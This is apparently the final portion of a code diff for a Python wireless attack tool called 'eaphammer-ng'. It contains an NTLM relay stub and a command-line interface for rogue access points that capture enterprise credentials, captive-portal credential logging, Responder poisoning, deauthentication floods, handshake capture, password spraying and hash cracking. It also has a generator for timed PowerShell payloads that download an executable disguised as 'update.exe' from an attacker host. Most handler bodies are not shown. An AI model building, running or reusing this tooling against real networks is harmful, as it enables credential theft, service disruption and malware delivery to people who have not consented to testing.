+        print("[*] Relaying to HTTP %s:%d as %s\\%s" % (target_host, target_port, domain, user))
+        # Implement HTTP NTLM relay
+        pass
+
+    def run(self):
+        """Start the relay server."""
+        self.running = True
+        # This is a framework - full implementation requires impacket or similar
+        print("[*] NTLM Relay server started on port %d" % self.listen_port)
+        print("[*] Targets: %s" % self.targets)
+        print("[!] Full relay implementation requires impacket library")
+        print("[!] For now, use captured hashes with: ntlmrelayx.py (impacket) or custom relay")
+'''
+
+
+def cmd_ntlm_relay(args):
+    """Start NTLM relay server or add credentials for relaying."""
+    if args.add:
+        # Add credential from loot file
+        if not os.path.exists(args.loot):
+            die("loot file not found: %s" % args.loot)
+        text = open(args.loot).read()
+        creds = parse_credout(text)
+        if not creds:
+            die("no mschapv2 hashes found in %s" % args.loot)
+        print("[*] Loaded %d credentials from %s" % (len(creds), args.loot))
+        for c in creds:
+            if c["type"] == "mschapv2":
+                print("  %s : challenge=%s response=%s" % (
+                    c["user"], c["challenge"][:16], c["response"][:16]))
+        # TODO: connect to relay server and send credentials
+        print("[*] Credentials ready for relay. Use with impacket's ntlmrelayx.py")
+        return
+
+    if args.generate_template:
+        out = args.generate_template
+        with open(out, "w") as fd:
+            fd.write(NTLM_RELAY_TEMPLATE)
+        print("[+] Relay template written to %s" % out)
+        print("[*] Customize targets and implement protocol handlers")
+        return
+
+    # Start relay server (placeholder framework)
+    class NTLMRelay:
+        def __init__(self, targets, listen_port):
+            self.targets = targets
+            self.listen_port = listen_port
+
+        def run(self):
+            print("[*] NTLM Relay server would listen on port %d" % self.listen_port)
+            print("[*] Targets: %s" % self.targets)
+            print("[!] Framework only - implement protocol handlers or use impacket's ntlmrelayx.py")
+
+    targets = []
+    for t in args.targets:
+        parts = t.split(":")
+        if len(parts) == 3:
+            targets.append((parts[0], int(parts[1]), parts[2]))
+        else:
+            targets.append((parts[0], int(parts[1]), "smb"))
+    relay = NTLMRelay(targets, args.port)
+    relay.run()
+    print("[*] NTLM Relay framework initialized")
+    print("[!] This is a framework - implement protocol handlers for production use")
+    print("[*] Recommended: use impacket's ntlmrelayx.py with captured hashes")
+
+
+# ---------------------------------------------------------------------------
+# CLI
+# ---------------------------------------------------------------------------
+
+def main():
+    print(BANNER, flush=True)
+    ap = argparse.ArgumentParser(prog="eaphammer-ng",
+                                 description="WPA-Enterprise rogue AP attacks via hostapd-mana")
+    sub = ap.add_subparsers(dest="cmd", required=True)
+
+    c = sub.add_parser("certs", help="generate CA/server certificates")
+    c.add_argument("--cn", default="auth.corp.local", help="server cert CN")
+    c.add_argument("--ca-cn", default="Corp Root CA")
+    c.add_argument("--org", default="Corp")
+    c.add_argument("--ou", default="IT")
+    c.add_argument("--country", default="US")
+    c.add_argument("--state", default="CA")
+    c.add_argument("--city", default="SF")
+    c.add_argument("--dh", action="store_true", help="also generate DH params (slow)")
+    c.add_argument("--force", action="store_true")
+    c.set_defaults(func=cmd_certs)
+
+    r = sub.add_parser("run", help="launch rogue AP and capture credentials")
+    r.add_argument("-i", "--iface", required=True)
+    r.add_argument("-e", "--essid", required=True)
+    r.add_argument("-c", "--channel", type=int)
+    r.add_argument("--hw-mode", default="g", choices=["g", "a"])
+    r.add_argument("--auth", default="wpa-eap", choices=["wpa-eap", "open", "wpa-psk"])
+    r.add_argument("--wpa-passphrase")
+    r.add_argument("--negotiate", default="balanced",
+                   choices=list(NEGOTIATE_PRESETS.keys()),
+                   help="EAP method negotiation preset (wpa-eap)")
+    r.add_argument("--karma", action="store_true", help="respond to any probe (karma)")
+    r.add_argument("--loud", action="store_true", help="loud mana mode")
+    r.add_argument("--known-ssids", nargs="+", metavar="SSID",
+                   help="known-beacons mode: only advertise these SSIDs")
+    r.add_argument("--portal", action="store_true",
+                   help="captive portal (open networks): dhcp+dns+http, logs creds")
+    r.add_argument("--capture", action="store_true",
+                   help="capture EAPOL handshakes (wpa-psk), convert to 22000 on stop")
+    r.add_argument("--cloaking", default="none", choices=["none", "full", "zeroes"],
+                   help="hide SSID in beacons (full=hidden, zeroes=zero-length)")
+    r.add_argument("--responder", action="store_true",
+                   help="launch Responder on the AP iface (portal networks): "
+                        "LLMNR/NBT-NS/MDNS poisoning")
+    r.add_argument("--deauth-iface",
+                   help="iface for deauth (2nd radio, or same as AP iface via monitor VIF)")
+    r.add_argument("--deauth-bssid", help="real AP BSSID to deauth (requires --deauth-iface)")
+    r.add_argument("--deauth-count", type=int, default=0)
+    r.add_argument("--pmf", default="disable", choices=["disable", "enable", "require"])
+    r.set_defaults(func=cmd_run)
+
+    p = sub.add_parser("pmkid", help="capture PMKID/handshakes from PSK networks via hcxdumptool")
+    p.add_argument("-i", "--iface", required=True, help="iface for hcxdumptool (monitor-capable)")
+    p.add_argument("-c", "--channel", type=int, default=6)
+    p.add_argument("--band", default="a", choices=["a", "b", "c"],
+                   help="hcxdumptool band suffix: a=2.4GHz, b=5GHz, c=6GHz")
+    p.add_argument("-t", "--timeout", type=int, default=60, help="capture seconds")
+    p.add_argument("--bpfc", help="BPF filter file (e.g. from --bpfc on target MAC/ESSID)")
+    p.set_defaults(func=cmd_pmkid)
+
+    pl = sub.add_parser("payload", help="generate a timed PowerShell payload")
+    pl.add_argument("--lhost", required=True, help="attacker host serving the payload")
+    pl.add_argument("--port", default="8080")
+    pl.add_argument("--exe", default="update.exe", help="payload binary name on lhost")
+    pl.add_argument("--delay", type=int, default=0, help="seconds to wait after trigger")
+    pl.add_argument("--trigger", default="3am",
+                    help="time-based trigger, e.g. '3am' or '3600' for seconds")
+    pl.add_argument("-o", "--out", required=True, help="output .ps1 path")
+    pl.set_defaults(func=cmd_payload)
+
+    s = sub.add_parser("eap-spray",
+                       help="password spray identities against a WPA-EAP network")
+    s.add_argument("-i", "--iface", required=True, help="managed-mode iface for wpa_supplicant")
+    s.add_argument("-e", "--essid", required=True)
+    s.add_argument("-b", "--bssid", required=True)
+    s.add_argument("--userlist", required=True)
+    s.add_argument("--passwords", required=True)
+    s.add_argument("--timeout", type=int, default=8, help="seconds per attempt")
+    s.add_argument("--lockout-delay", type=int, default=0,
+                   help="seconds to sleep after N failures")
+    s.set_defaults(func=cmd_eap_spray)
+
+    sc = sub.add_parser("scan", help="discover wireless networks via airodump-ng")
+    sc.add_argument("-i", "--iface", required=True, help="wireless interface")
+    sc.add_argument("-t", "--timeout", type=int, default=15, help="scan duration seconds")
+    sc.add_argument("-c", "--channels", default="all",
+                    help="channel list (e.g. 1-14,36-48,149-177); 'all' = hop "
+                         "whole band via --band")
+    sc.add_argument("--band", default="all", choices=["all", "2ghz", "5ghz"],
+                    help="band to hop when --channels=all")
+    sc.add_argument("--wpa-only", action="store_true", help="show only WPA/WPA2/WPA3 networks")
+    sc.add_argument("--eap-only", action="store_true", help="show only enterprise (802.1X) networks")
+    sc.add_argument("--open-only", action="store_true", help="show only open networks")
+    sc.add_argument("--essid-filter", help="filter by ESSID substring")
+    sc.add_argument("--limit", type=int, default=30, help="max results to display")
+    sc.add_argument("--show-clients", action="store_true", help="show associated clients")
+    sc.add_argument("-b", "--bssid", help="BSSID to show clients for (with --show-clients)")
+    sc.add_argument("--no-monitor", action="store_true", help="interface is already in monitor mode")
+    sc.set_defaults(func=cmd_scan)
+
+    cs = sub.add_parser("cert-scan",
+                        help="capture and analyze the real AP's RADIUS server certificate")
+    cs.add_argument("-i", "--iface", required=True, help="managed-mode interface")
+    cs.add_argument("-e", "--essid", required=True)
+    cs.add_argument("-b", "--bssid", help="optional BSSID to lock onto")
+    cs.add_argument("-t", "--timeout", type=int, default=20, help="probe seconds")
+    cs.set_defaults(func=cmd_cert_scan)
+
+    idp = sub.add_parser("idents",
+                         help="harvest enterprise usernames (EAP identities) from clients")
+    idp.add_argument("-i", "--iface", required=True)
+    idp.add_argument("-e", "--essid", required=True)
+    idp.add_argument("-c", "--channel", type=int)
+    idp.add_argument("--hw-mode", default="g", choices=["g", "a"])
+    idp.add_argument("--loud", action="store_true",
+                     help="respond to any probe so nearby clients find us")
+    idp.set_defaults(func=cmd_idents)
+
+    d = sub.add_parser("deauth", help="deauthenticate clients off the real AP")
+    d.add_argument("-i", "--iface", required=True, help="iface to use (switched to monitor)")
+    d.add_argument("-b", "--bssid", help="real AP BSSID (deauths its clients)")
+    d.add_argument("-s", "--stations", nargs="*", help="specific client MACs")
+    d.add_argument("-c", "--channel", type=int)
+    d.add_argument("-n", "--count", type=int, default=0,
+                   help="deauth frames per client (0 = continuous)")
+    d.add_argument("--restore-managed", action="store_true")
+    d.set_defaults(func=cmd_deauth)
+
+    k = sub.add_parser("crack", help="crack captured mschapv2 hashes with asleap")
+    k.add_argument("--loot", required=True)
+    k.add_argument("--wordlist", required=True)
+    k.set_defaults(func=cmd_crack)
+
+    cc = sub.add_parser("client-cert-scan",
+                        help="extract client certificates from EAP-TLS pcap captures")
+    cc.add_argument("-p", "--pcap", required=True, help="pcap file with EAP-TLS auths")
+    cc.set_defaults(func=cmd_client_cert_scan)
+
+    et = sub.add_parser("eap-tls-rogue",
+                        help="rogue AP that requests client certificates via EAP-TLS")
+    et.add_argument("-i", "--iface", required=True)
+    et.add_argument("-e", "--essid", required=True)
+    et.add_argument("-c", "--channel", type=int)
+    et.add_argument("--hw-mode", default="g", choices=["g", "a"])
+    et.add_argument("--loud", action="store_true", help="loud mana mode")
+    et.set_defaults(func=cmd_eap_tls_rogue)
+
+    sae = sub.add_parser("sae-capture",
+                         help="capture WPA3 SAE handshakes using hcxdumptool")
+    sae.add_argument("-i", "--iface", required=True, help="monitor-capable interface")
+    sae.add_argument("-c", "--channel", type=int, default=6)
+    sae.add_argument("--band", default="a", choices=["a", "b", "c"],
+                     help="hcxdumptool band suffix: a=2.4GHz, b=5GHz, c=6GHz")
+    sae.add_argument("-t", "--timeout", type=int, default=60, help="capture seconds")
+    sae.add_argument("--bpfc", help="BPF filter file")
+    sae.set_defaults(func=cmd_sae_capture)
+
+    db = sub.add_parser("dragonblood",
+                        help="offline Dragonblood attack against SAE handshake (hashcat -m 22001)")
+    db.add_argument("--hash", required=True, help="hashcat 22001 format hash file")
+    db.add_argument("--wordlist", required=True)
+    db.set_defaults(func=cmd_dragonblood)
+
+    nr = sub.add_parser("ntlm-relay",
+                        help="NTLM relay framework (add creds from loot, or generate template)")
+    nr.add_argument("--loot", help="loot file with captured hashes to load for relay")
+    nr.add_argument("--add", action="store_true", help="load credentials from --loot")
+    nr.add_argument("--targets", nargs="*", default=[],
+                    help="relay targets as host:port:proto (e.g. 192.168.1.10:445:smb)")
+    nr.add_argument("--port", type=int, default=445, help="relay listen port")
+    nr.add_argument("--generate-template", metavar="FILE",
+                    help="generate Python relay template to FILE")
+    nr.set_defaults(func=cmd_ntlm_relay)
+
+    args = ap.parse_args()
+    if getattr(args, "known_ssids", None):
+        args.known_ssids = [s for s in args.known_ssids if s]
+    args.func(args)
+
+
+if __name__ == "__main__":
+    main()
